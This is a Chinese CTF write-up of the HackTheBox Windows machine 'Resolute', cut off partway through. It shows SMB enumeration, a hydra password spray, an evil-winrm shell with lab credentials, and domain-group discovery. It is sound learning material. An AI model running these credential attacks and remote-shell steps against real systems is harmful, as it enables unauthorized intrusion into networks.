@@ -1,0 +1,429 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="知识点 ：信息收集和dnsadmins用户组提权">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB-Windows-Resolute">
+<meta property="og:url" content="https://owefsad.github.io/HTB-Windows-Resolute.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="知识点 ：信息收集和dnsadmins用户组提权">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://owefsad.github.io/HTB-Windows-Resolute/resolute-infocard.png">
+<meta property="article:published_time" content="2020-06-07T03:27:41.000Z">
+<meta property="article:modified_time" content="2026-12-02T14:01:51.760Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="dnsadmins">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://owefsad.github.io/HTB-Windows-Resolute/resolute-infocard.png">
+
+
+<link rel="canonical" href="https://owefsad.github.io/HTB-Windows-Resolute.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/HTB-Windows-Resolute.html","path":"HTB-Windows-Resolute.html","title":"HTB-Windows-Resolute"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>HTB-Windows-Resolute | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86"><span class="nav-number">1.</span> <span class="nav-text">信息收集</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E8%8E%B7%E5%8F%96melanie%E7%94%A8%E6%88%B7"><span class="nav-number">2.</span> <span class="nav-text">获取melanie用户</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#melanie-to-ryan"><span class="nav-number">3.</span> <span class="nav-text">melanie to ryan</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#ryan-to-system"><span class="nav-number">4.</span> <span class="nav-text">ryan to system</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%94%A8%E6%88%B7%E7%BB%84dnsadmins%E6%8F%90%E6%9D%83"><span class="nav-number">5.</span> <span class="nav-text">用户组dnsadmins提权</span></a><ol class="nav-child"><li class="nav-item nav-level-5"><a class="nav-link" href="#nc%E6%94%B6%E5%88%B0system%E6%9D%83%E9%99%90%E7%9A%84shell"><span class="nav-number">5.1.</span> <span class="nav-text">nc收到system权限的shell</span></a></li><li class="nav-item nav-level-5"><a class="nav-link" href="#%E6%8B%BF%E5%88%B0root%E6%9D%83%E9%99%90"><span class="nav-number">5.2.</span> <span class="nav-text">拿到root权限</span></a></li></ol></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%8F%82%E8%80%83%E6%96%87%E7%AB%A0"><span class="nav-number">6.</span> <span class="nav-text">参考文章</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/HTB-Windows-Resolute.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="HTB-Windows-Resolute | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          HTB-Windows-Resolute
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2020-06-07 11:27:41" itemprop="dateCreated datePublished" datetime="2020-06-07T11:27:41+08:00">2020-06-07</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p><img src="/HTB-Windows-Resolute/resolute-infocard.png" alt="infocard"></p>
+<p>知识点 ：<br>信息收集和dnsadmins用户组提权</p>
+<span id="more"></span>
+<h4 id="信息收集"><a href="#信息收集" class="headerlink" title="信息收集"></a>信息收集</h4><p>端口扫描</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Nmap 7.70 scan initiated Sat Jun  6 11:11:59 2020 as: nmap -sC -sV -p 53,88,135,139,389,445,464,593,636,3268,5985,9389,49665,49666,49667,49671,49677,49688 -oA scan/Resolute 10.10.10.169</span></span><br><span class="line">Nmap scan report <span class="keyword">for</span> localhost (10.10.10.169)</span><br><span class="line">Host is up (0.26s latency).</span><br><span class="line"></span><br><span class="line">PORT      STATE SERVICE      VERSION</span><br><span class="line">53/tcp    open  domain?</span><br><span class="line">| fingerprint-strings:</span><br><span class="line">|   DNSVersionBindReqTCP:</span><br><span class="line">|     version</span><br><span class="line">|_    <span class="built_in">bind</span></span><br><span class="line">88/tcp    open  kerberos-sec Microsoft Windows Kerberos (server <span class="keyword">time</span>: 2020-06-06 03:23:16Z)</span><br><span class="line">135/tcp   open  msrpc        Microsoft Windows RPC</span><br><span class="line">139/tcp   open  netbios-ssn  Microsoft Windows netbios-ssn</span><br><span class="line">389/tcp   open  ldap         Microsoft Windows Active Directory LDAP (Domain: megabank.local, Site: Default-First-Site-Name)</span><br><span class="line">445/tcp   open  microsoft-ds Windows Server 2016 Standard 14393 microsoft-ds (workgroup: MEGABANK)</span><br><span class="line">464/tcp   open  kpasswd5?</span><br><span class="line">593/tcp   open  ncacn_http   Microsoft Windows RPC over HTTP 1.0</span><br><span class="line">636/tcp   open  tcpwrapped</span><br><span class="line">3268/tcp  open  ldap         Microsoft Windows Active Directory LDAP (Domain: megabank.local, Site: Default-First-Site-Name)</span><br><span class="line">5985/tcp  open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span><br><span class="line">|_http-server-header: Microsoft-HTTPAPI/2.0</span><br><span class="line">|_http-title: Not Found</span><br><span class="line">9389/tcp  open  mc-nmf       .NET Message Framing</span><br><span class="line">49665/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49666/tcp open  unknown</span><br><span class="line">49667/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49671/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49677/tcp open  unknown</span><br><span class="line">49688/tcp open  unknown</span><br><span class="line">1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :</span><br><span class="line">SF-Port53-TCP:V=7.70%I=7%D=6/6%Time=5EDB098C%P=x86_64-apple-darwin17.3.0%r</span><br><span class="line">SF:(DNSVersionBindReqTCP,20,<span class="string">&quot;\0\x1e\0\x06\x81\x04\0\x01\0\0\0\0\0\0\x07ver</span></span><br><span class="line"><span class="string">SF:sion\x04bind\0\0\x10\0\x03&quot;</span>);</span><br><span class="line">Service Info: Host: RESOLUTE; OS: Windows; CPE: cpe:/o:microsoft:windows</span><br><span class="line"></span><br><span class="line">Host script results:</span><br><span class="line">|_clock-skew: mean: 2h31m09s, deviation: 4h02m31s, median: 11m08s</span><br><span class="line">| smb-os-discovery:</span><br><span class="line">|   OS: Windows Server 2016 Standard 14393 (Windows Server 2016 Standard 6.3)</span><br><span class="line">|   Computer name: Resolute</span><br><span class="line">|   NetBIOS computer name: RESOLUTE\x00</span><br><span class="line">|   Domain name: megabank.local</span><br><span class="line">|   Forest name: megabank.local</span><br><span class="line">|   FQDN: Resolute.megabank.local</span><br><span class="line">|_  System <span class="keyword">time</span>: 2020-06-05T20:24:10-07:00</span><br><span class="line">| smb-security-mode:</span><br><span class="line">|   account_used: guest</span><br><span class="line">|   authentication_level: user</span><br><span class="line">|   challenge_response: supported</span><br><span class="line">|_  message_signing: required</span><br><span class="line">| smb2-security-mode:</span><br><span class="line">|   2.02:</span><br><span class="line">|_    Message signing enabled and required</span><br><span class="line">| smb2-time:</span><br><span class="line">|   <span class="built_in">date</span>: 2020-06-06 11:24:11</span><br><span class="line">|_  start_date: 2020-06-06 00:29:52</span><br><span class="line"></span><br><span class="line">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</span><br><span class="line"><span class="comment"># Nmap done at Sat Jun  6 11:13:15 2020 -- 1 IP address (1 host up) scanned in 75.81 seconds</span></span><br></pre></td></tr></table></figure>
+
+<p>135、139、445端口开放，存在SMB服务，使用<code>enum4linux</code>进行信息收集，</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ enum4linux 10.10.10.169</span><br></pre></td></tr></table></figure>
+
+<p>发现的有意思的事情：</p>
+<ul>
+<li>域主机，域名：MEGABANK</li>
+<li>发现账号密码：marko Welcome123!</li>
+<li>用户列表：<figure class="highlight dart"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><span class="line"><span class="title class_">Administrator</span></span><br><span class="line"><span class="title class_">Guest</span></span><br><span class="line">krbtgt</span><br><span class="line"><span class="title class_">DefaultAccount</span></span><br><span class="line">ryan</span><br><span class="line">marko</span><br><span class="line">sunita</span><br><span class="line">abigail</span><br><span class="line">marcus</span><br><span class="line">sally</span><br><span class="line">fred</span><br><span class="line">angela</span><br><span class="line">felicia</span><br><span class="line">gustavo</span><br><span class="line">ulf</span><br><span class="line">stevie</span><br><span class="line">claire</span><br><span class="line">paulo</span><br><span class="line">steve</span><br><span class="line">annette</span><br><span class="line">annika</span><br><span class="line">per</span><br><span class="line">claude</span><br><span class="line">melanie</span><br><span class="line">zach</span><br><span class="line">simon</span><br><span class="line">naoki</span><br></pre></td></tr></table></figure></li>
+</ul>
+<h4 id="获取melanie用户"><a href="#获取melanie用户" class="headerlink" title="获取melanie用户"></a>获取melanie用户</h4><p>使用<code>enum4linux</code>、<code>smbclient</code>登录，失败，于是使用发现的所有用户名和密码爆破SMB服务，寻找可用账号；</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">$ hydra -L users.txt -P passwd.txt 10.10.10.169 smb</span><br><span class="line">Hydra v9.0 (c) 2019 by van Hauser/THC - Please <span class="keyword">do</span> not use <span class="keyword">in</span> military or secret service organizations, or <span class="keyword">for</span> illegal purposes.</span><br><span class="line"></span><br><span class="line">Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2020-06-02 22:32:33</span><br><span class="line">[INFO] Reduced number of tasks to 1 (smb does not like parallel connections)</span><br><span class="line">[DATA] max 1 task per 1 server, overall 1 task, 27 login tries (l:27/p:1), ~27 tries per task</span><br><span class="line">[DATA] attacking smb://10.10.10.169:445/</span><br><span class="line">[445][smb] host: 10.10.10.169   login: melanie   password: Welcome123!</span><br><span class="line">1 of 1 target successfully completed, 1 valid password found</span><br><span class="line">Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2020-06-02 22:33:24</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>我是用mac爆破时，如果使用smb:&#x2F;&#x2F;10.10.10.169则无法爆破出账号密码，如果使用10.10.10.169 smb则可以爆破出来。</p>
+</blockquote>
+<p>最后爆破出<code>melanie Welcome123!</code></p>
+<p>由于开放5985端口wsman服务，于是直接使用evil-winrm获取终端：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$</span> evil<span class="literal">-winrm</span> <span class="literal">-i</span> <span class="number">10.10</span>.<span class="number">10.169</span> <span class="literal">-u</span> melanie <span class="literal">-p</span> <span class="string">&#x27;Welcome123!&#x27;</span></span><br><span class="line"></span><br><span class="line">Info: Starting Evil<span class="literal">-WinRM</span> shell v1.<span class="number">7</span></span><br><span class="line"></span><br><span class="line">Info: Establishing connection to remote endpoint</span><br><span class="line"></span><br><span class="line">*Evil<span class="literal">-WinRM</span>* <span class="built_in">PS</span> C:\Users\melanie\Documents&gt; <span class="built_in">ls</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line">    Directory: C:\Users\melanie\Documents</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">Mode                LastWriteTime         Length Name</span><br><span class="line"><span class="literal">----</span>                <span class="literal">-------------</span>         <span class="literal">------</span> <span class="literal">----</span></span><br><span class="line"><span class="literal">-a----</span>         <span class="number">6</span>/<span class="number">5</span>/<span class="number">2020</span>  <span class="number">10</span>:<span class="number">34</span> AM         <span class="number">241664</span> winpeas.exe</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">*Evil<span class="literal">-WinRM</span>* <span class="built_in">PS</span> C:\Users\melanie\Documents&gt; <span class="built_in">cd</span> ../desktop</span><br><span class="line">*Evil<span class="literal">-WinRM</span>* <span class="built_in">PS</span> C:\Users\melanie\desktop&gt; <span class="built_in">ls</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line">    Directory: C:\Users\melanie\desktop</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">Mode                LastWriteTime         Length Name</span><br><span class="line"><span class="literal">----</span>                <span class="literal">-------------</span>         <span class="literal">------</span> <span class="literal">----</span></span><br><span class="line"><span class="literal">-ar---</span>        <span class="number">12</span>/<span class="number">3</span>/<span class="number">2019</span>   <span class="number">7</span>:<span class="number">33</span> AM             <span class="number">32</span> user.txt</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">*Evil<span class="literal">-WinRM</span>* <span class="built_in">PS</span> C:\Users\melanie\desktop&gt; <span class="built_in">type</span> user.txt</span><br><span class="line"><span class="number">0</span>c3be45fcfe249796ccbee8d3a978540</span><br></pre></td></tr></table></figure>
+
+
+<h4 id="melanie-to-ryan"><a href="#melanie-to-ryan" class="headerlink" title="melanie to ryan"></a>melanie to ryan</h4><p>上传内网信息收集工具，进行信息收集，查看文件系统，在PowerShell_transcript.RESOLUTE.OJuoBGhU.20191203063201.txt文件中找到域用户<code>megabank\ryan</code>及账号密码</p>
+<figure class="highlight css"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cmd /c net <span class="selector-tag">use</span> <span class="attribute">X</span>: \\fs01\backups ryan Serv3r4Admin4cc123!</span><br></pre></td></tr></table></figure>
+
+<h4 id="ryan-to-system"><a href="#ryan-to-system" class="headerlink" title="ryan to system"></a>ryan to system</h4><p>查看用户所在的用户组</p>
+<ul>
+<li><code>net user ryan /domain</code></li>
+<li><code>whoami /groups</code></li>
+</ul>
+<figure class="highlight crmsh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br></pre></td><td class="code"><pre><span class="line">*Evil-WinRM* PS C:\Users\ryan&gt; net <span class="keyword">user</span> <span class="title">ryan</span> /domain</span><br><span class="line"><span class="keyword">User</span> <span class="title">name</span>                    ryan</span><br><span class="line">Full Name                    Ryan Bertrand</span><br><span class="line">Comment</span><br><span class="line">User&#x27;s comment</span><br><span class="line">Country/region code          <span class="number">000</span> (System Default)</span><br><span class="line">Account active               Yes</span><br><span class="line">Account expires              Never</span><br><span class="line"></span><br><span class="line">Password last set            <span class="number">6</span>/<span class="number">5</span>/<span class="number">2020</span> <span class="number">8</span>:<span class="number">43</span>:<span class="number">02</span> PM</span><br><span class="line">Password expires             Never</span><br><span class="line">Password changeable          <span class="number">6</span>/<span class="number">6</span>/<span class="number">2020</span> <span class="number">8</span>:<span class="number">43</span>:<span class="number">02</span> PM</span><br><span class="line">Password required            Yes</span><br><span class="line"><span class="keyword">User</span> <span class="title">may</span> change password     Yes</span><br><span class="line"></span><br><span class="line">Workstations allowed         All</span><br><span class="line">Logon script</span><br><span class="line"><span class="keyword">User</span> <span class="title">profile</span></span><br><span class="line">Home directory</span><br><span class="line">Last logon                   <span class="number">6</span>/<span class="number">5</span>/<span class="number">2020</span> <span class="number">10</span>:<span class="number">16</span>:<span class="number">17</span> AM</span><br><span class="line"></span><br><span class="line">Logon hours allowed          All</span><br><span class="line"></span><br><span class="line">Local <span class="keyword">Group</span> <span class="title">Memberships</span></span><br><span class="line">Global <span class="keyword">Group</span> <span class="title">memberships</span>     *Domain Users         *Contractors</span><br><span class="line">The command completed successfully.</span><br><span class="line"></span><br><span class="line">*Evil-WinRM* PS C:\Users\ryan&gt; whoami /groups</span><br><span class="line"></span><br><span class="line"><span class="keyword">GROUP</span> <span class="title">INFORMATION</span></span><br><span class="line">-----------------</span><br><span class="line"></span><br><span class="line"><span class="keyword">Group</span> <span class="title">Name</span>                                 <span class="keyword">Type</span>             SID                                            <span class="keyword">Attributes</span></span><br><span class="line">========================================== ================ ============================================== ===============================================================</span><br><span class="line">Everyone                                   Well-known <span class="keyword">group</span> <span class="title">S-1-1-0</span>                                        Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">BUILTIN</span>\Users                              Alias            S-<span class="number">1</span>-<span class="number">5</span>-<span class="number">32</span>-<span class="number">545</span>                                   Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">BUILTIN</span>\Pre-Windows <span class="number">2000</span> Compatible Access Alias            S-<span class="number">1</span>-<span class="number">5</span>-<span class="number">32</span>-<span class="number">554</span>                                   Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">BUILTIN</span>\Remote Management Users            Alias            S-<span class="number">1</span>-<span class="number">5</span>-<span class="number">32</span>-<span class="number">580</span>                                   Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">NT</span> AUTHORITY\NETWORK                       Well-known <span class="keyword">group</span> <span class="title">S-1-5-2</span>                                        Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">NT</span> AUTHORITY\Authenticated Users           Well-known <span class="keyword">group</span> <span class="title">S-1-5-11</span>                                       Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">NT</span> AUTHORITY\This Organization             Well-known <span class="keyword">group</span> <span class="title">S-1-5-15</span>                                       Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">MEGABANK</span>\Contractors                       <span class="keyword">Group</span>            <span class="title">S-1-5-21-1392959593-3013219662-3596683436-1103</span> Mandatory group, Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">MEGABANK</span>\DnsAdmins                         Alias            S-<span class="number">1</span>-<span class="number">5</span>-<span class="number">21</span>-<span class="number">1392959593</span>-<span class="number">3013219662</span>-<span class="number">3596683436</span>-<span class="number">1101</span> Mandatory group, Enabled by default, Enabled group, Local <span class="keyword">Group</span></span><br><span class="line"><span class="title">NT</span> AUTHORITY\NTLM Authentication           Well-known <span class="keyword">group</span> <span class="title">S-1-5-64-10</span>                                    Mandatory group, 